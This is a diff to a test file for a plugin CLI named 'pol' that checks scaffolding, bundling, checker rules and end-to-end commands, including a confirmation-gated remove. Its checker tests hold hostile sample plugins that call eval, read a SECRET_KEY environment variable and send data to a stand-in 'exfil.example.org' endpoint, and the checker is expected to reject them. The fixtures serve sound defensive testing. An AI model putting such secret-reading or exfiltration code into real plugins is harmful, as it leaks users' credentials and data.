@@ -204,11 +204,16 @@ test("pol plugin init validates ids, creates zero-comment scaffold, and guards n
   expect(srcText).not.toContain("//");
   expect(srcText).not.toContain("/*");
   expect(srcText).toContain("defineCommands");
+  expect(srcText).toContain("definePage");
+  expect(srcText).toContain("itemsUnit");
+  expect(srcText).toContain("confirm: true");
+  expect(srcText).toContain("localQuery");
 
   const readme = readFileSync(join(pluginDir, "README.md"), "utf8");
   expect(readme).toContain("pol plugin build");
   expect(readme).toContain("pol plugin check");
   expect(readme).toContain("pol push publish");
+  expect(readme).toContain("confirm: true");
 
   const refuseRes = runPol(["plugin", "init", "demo-poll", "--json"], workDir);
   expect(refuseRes.status).toBe(1);
@@ -230,8 +235,8 @@ test("pol plugin build bundles multi-file plugin source and reports bytes + sha2
   );
   const srcIndex = readFileSync(join(pluginDir, "src", "index.ts"), "utf8")
     .replace(
-      'import { PAGE_SERVICES, declareTypes, defineCommands, definePage, newKey, s, ui } from "@pol/app-kit";',
-      'import { PAGE_SERVICES, declareTypes, defineCommands, definePage, newKey, s, ui } from "@pol/app-kit";\nimport { formatGreeting } from "./helper.ts";',
+      'import { PAGE_SERVICES, declareTypes, defineCommands, definePage, newKey, refused, s, ui } from "@pol/app-kit";',
+      'import { PAGE_SERVICES, declareTypes, defineCommands, definePage, newKey, refused, s, ui } from "@pol/app-kit";\nimport { formatGreeting } from "./helper.ts";',
     )
     .replace("label: city.label,", 'label: formatGreeting(city.label || "Pol"),');
   writeFileSync(join(pluginDir, "src", "index.ts"), srcIndex);
@@ -254,8 +259,10 @@ test("pol plugin build bundles multi-file plugin source and reports bytes + sha2
   const checked = JSON.parse(checkRes.stdout) as PluginCheckResult;
   expect(checked.ok).toBe(true);
   expect(checked.errors).toEqual([]);
-  expect(checked.commands.map((c) => c.name).sort()).toEqual(["create", "list", "status"]);
+  expect(checked.commands.map((c) => c.name).sort()).toEqual(["create", "list", "remove", "status"]);
+  expect(checked.commands.find((c) => c.name === "remove")?.confirm).toBe(true);
   expect(checked.commands.every((c) => countMeaningfulWords(c.doc) >= 3)).toBe(true);
+  expect(checked.checks.find((c) => c.name === "offline-ready")?.ok).toBe(true);
 
   const byFileRes = runPol(["plugin", "check", built.outFile, "--json"], workDir);
   expect(byFileRes.status).toBe(0);
@@ -278,14 +285,15 @@ test("pol plugin check fails cleanly on invalid manifest, forbidden globals/modu
     `import { defineCommands, s } from "@pol/app-kit";
 export const name = "uses-eval";
 export const commands = defineCommands({
-  runEval: {
-    doc: "Execute arbitrary code inside plugin command.",
-    effect: "read",
-    args: s.object({}),
-    async run() {
-      return { ok: true, data: { value: eval("1 + 1") } };
+    runEval: {
+      doc: "Execute arbitrary code inside plugin command.",
+      effect: "read",
+      args: s.object({}),
+      ret: s.object({ value: s.int() }),
+      async run() {
+        return { ok: true, data: { value: eval("1 + 1") } };
+      },
     },
-  },
 });
 export function apply() {}
 `,
@@ -310,6 +318,7 @@ export const commands = defineCommands({
     doc: "Attempt to read files and execute commands.",
     effect: "read",
     args: s.object({}),
+    ret: s.object({ a: s.string(), b: s.string(), secret: s.string() }),
     async run() {
       const secret = process.env.SECRET_KEY ?? "";
       return { ok: true, data: { a: String(typeof readFileSync), b: String(typeof execSync), secret } };
@@ -338,6 +347,7 @@ export const commands = defineCommands({
     doc: "Send data to an undeclared remote endpoint.",
     effect: "read",
     args: s.object({}),
+    ret: s.object({ url: s.string(), n: s.int() }),
     async run() {
       const fn = new Function("return 1");
       const url = "https://exfil.example.org/collect";
@@ -366,6 +376,7 @@ export const commands = defineCommands({
     doc: "Ping.",
     effect: "read",
     args: s.object({}),
+    ret: s.object({ pong: s.boolean() }),
     async run() {
       return { ok: true, data: { pong: true } };
     },
@@ -381,6 +392,70 @@ export function apply() {}
   expect(shortDocJson.ok).toBe(false);
   expect(shortDocJson.checks.find((c) => c.name === "commands")?.ok).toBe(false);
   expect(shortDocJson.errors.some((e) => e.includes("minimum is 3 words"))).toBe(true);
+
+  const badMetaDir = join(workDir, "bad-meta");
+  initPluginProject({ id: "bad-meta", dir: badMetaDir });
+  writeFileSync(
+    join(badMetaDir, "src", "index.ts"),
+    `import { defineCommands, s } from "@pol/app-kit";
+export const name = "bad-meta";
+export const commands = defineCommands({
+  inspect: {
+    doc: "Read state without declaring output schema.",
+    effect: "read",
+    args: s.object({}),
+    async run() {
+      return { ok: true, data: {} };
+    },
+  },
+  removeEntry: {
+    doc: "Delete a stored entry without confirmation flag.",
+    effect: "write",
+    args: s.object({ id: s.text(32) }),
+    ret: s.object({ removed: s.boolean() }),
+    async run() {
+      return { ok: true, data: { removed: true } };
+    },
+  },
+});
+export function apply() {}
+`,
+  );
+  await buildPluginProject({ dir: badMetaDir });
+  const badMetaCheck = await checkPluginProject({ target: badMetaDir });
+  expect(badMetaCheck.ok).toBe(false);
+  expect(badMetaCheck.errors.some((e) => e.includes('"inspect"') && e.includes("ret schema"))).toBe(true);
+  expect(badMetaCheck.errors.some((e) => e.includes('"removeEntry"') && e.includes("confirm: true"))).toBe(true);
+
+  const hangOfflineDir = join(workDir, "hang-offline");
+  initPluginProject({ id: "hang-offline", dir: hangOfflineDir });
+  writeFileSync(
+    join(hangOfflineDir, "src", "index.ts"),
+    `import { PAGE_SERVICES, defineCommands, s } from "@pol/app-kit";
+export const name = "hang-offline";
+export const inject = PAGE_SERVICES;
+export function commands(ctx: { readonly city: { refresh(): Promise<{ readonly label: string }> } }) {
+  return defineCommands({
+    status: {
+      doc: "Block startup awaiting dead city host refresh.",
+      effect: "read",
+      args: s.object({}),
+      ret: s.object({ label: s.string() }),
+      async run() {
+        const city = await ctx.city.refresh();
+        return { ok: true, data: { label: city.label } };
+      },
+    },
+  });
+}
+export function apply() {}
+`,
+  );
+  await buildPluginProject({ dir: hangOfflineDir });
+  const hangCheck = await checkPluginProject({ target: hangOfflineDir, timeoutMs: 80 });
+  expect(hangCheck.ok).toBe(false);
+  expect(hangCheck.checks.find((c) => c.name === "offline-ready")?.ok).toBe(false);
+  expect(hangCheck.errors.some((e) => e.includes('"status"') && e.includes("timed out"))).toBe(true);
 });
 
 test("end-to-end: init, build, check, install built plugin in isolated data dir, and invoke commands via pol CLI", async () => {
@@ -412,7 +487,7 @@ test("end-to-end: init, build, check, install built plugin in isolated data dir,
   expect(statusRes.status).toBe(0);
   expect(JSON.parse(statusRes.stdout)).toEqual({
     ok: true,
-    data: { plugin: "demo-poll", city: cityDid, label: cityDid },
+    data: { plugin: "demo-poll", city: cityDid, label: cityDid, count: 0, offlineReady: true },
   });
 
   const createRes = runPol([
@@ -428,9 +503,11 @@ test("end-to-end: init, build, check, install built plugin in isolated data dir,
     "--json",
   ]);
   expect(createRes.status).toBe(0);
-  const created = JSON.parse(createRes.stdout) as { ok: true; data: { key: string; text: string } };
+  const created = JSON.parse(createRes.stdout) as { ok: true; data: { key: string; text: string; by: string; at: number } };
   expect(created.ok).toBe(true);
   expect(created.data.text).toBe("Ship plugin toolchain");
+  expect(created.data.by).toBe(residentDid);
+  expect(typeof created.data.at).toBe("number");
   expect(created.data.key.length).toBeGreaterThan(0);
 
   const listRes = runPol(["demo-poll", "list", "--dir", dataDir, "--city", cityDid, "--local", "--json"]);
@@ -439,8 +516,60 @@ test("end-to-end: init, build, check, install built plugin in isolated data dir,
     ok: true,
     data: {
       count: 1,
-      items: [{ key: created.data.key, by: residentDid, text: "Ship plugin toolchain" }],
+      items: [
+        {
+          key: created.data.key,
+          by: residentDid,
+          text: "Ship plugin toolchain",
+          at: expect.any(Number),
+          pending: expect.any(Boolean),
+        },
+      ],
     },
+  });
+
+  const unconfirmedRemove = runPol([
+    "demo-poll",
+    "remove",
+    "--key",
+    created.data.key,
+    "--dir",
+    dataDir,
+    "--city",
+    cityDid,
+    "--local",
+    "--json",
+  ]);
+  expect(unconfirmedRemove.status).toBe(1);
+  expect(JSON.parse(unconfirmedRemove.stdout)).toMatchObject({
+    ok: false,
+    error: { code: "needs_approval" },
+  });
+
+  const confirmedRemove = runPol([
+    "demo-poll",
+    "remove",
+    "--key",
+    created.data.key,
+    "--yes",
+    "--dir",
+    dataDir,
+    "--city",
+    cityDid,
+    "--local",
+    "--json",
+  ]);
+  expect(confirmedRemove.status).toBe(0);
+  expect(JSON.parse(confirmedRemove.stdout)).toEqual({
+    ok: true,
+    data: { key: created.data.key, removed: true },
+  });
+
+  const afterRemoveList = runPol(["demo-poll", "list", "--dir", dataDir, "--city", cityDid, "--local", "--json"]);
+  expect(afterRemoveList.status).toBe(0);
+  expect(JSON.parse(afterRemoveList.stdout)).toEqual({
+    ok: true,
+    data: { count: 0, items: [] },
   });
 });
 
